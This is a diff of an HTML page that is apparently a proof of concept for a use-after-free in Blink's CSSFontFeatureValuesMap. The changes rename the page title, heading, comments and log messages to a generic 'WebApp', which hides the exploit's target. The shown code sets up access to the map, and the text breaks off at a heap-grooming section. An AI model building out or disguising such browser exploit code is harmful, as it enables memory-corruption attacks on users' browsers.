@@ -3,7 +3,7 @@
 <html>
 <head>
   <meta charset="utf-8">
-  <title>CSSFontFeatureValuesMap</title>
+  <title>WebApp</title>
   <style>
     body { font-family: monospace; background: #111; color: #0f0; padding: 20px; }
     #log { white-space: pre; font-size: 13px; }
@@ -30,7 +30,7 @@
   </style>
 </head>
 <body>
-<h2>CSSFontFeatureValuesMap UAF</h2>
+<h2>WebApp UAF</h2>
 <div id="log"></div>
 
 <script>
@@ -45,7 +45,7 @@ function print(msg, cls = "") {
 }
 
 print("[*]  starting...", "info");
-print("[*] Target: CSSFontFeatureValuesMap iterator invalidation (UAF)", "info");
+print("[*] Target: WebApp iterator invalidation (UAF)", "info");
 print("[*] Blink source: css_font_feature_values_map.cc", "info");
 print("");
 
@@ -59,14 +59,14 @@ if (!sheet || sheet.cssRules.length === 0) {
 const rule = sheet.cssRules[0];
 print("[+] CSSFontFeatureValuesRule found: " + rule.fontFamily, "ok");
 
-// CSSFontFeatureValuesMap object
+// WebApp object
 // In Blink, this object is a CSSOM wrapper around the FontFeatureAliases HashMap.
 const map = rule.styleset;
 if (!map) {
   print("[!] ERROR: rule.styleset is not accessible. Browser may not support this API.", "fail");
   throw new Error("styleset not available");
 }
-print("[+] CSSFontFeatureValuesMap obtained. Size: " + map.size, "ok");
+print("[+] WebApp obtained. Size: " + map.size, "ok");
 print("");
 
 // ─── 2. Heap Grooming ────────────────────────────────────────────────────────
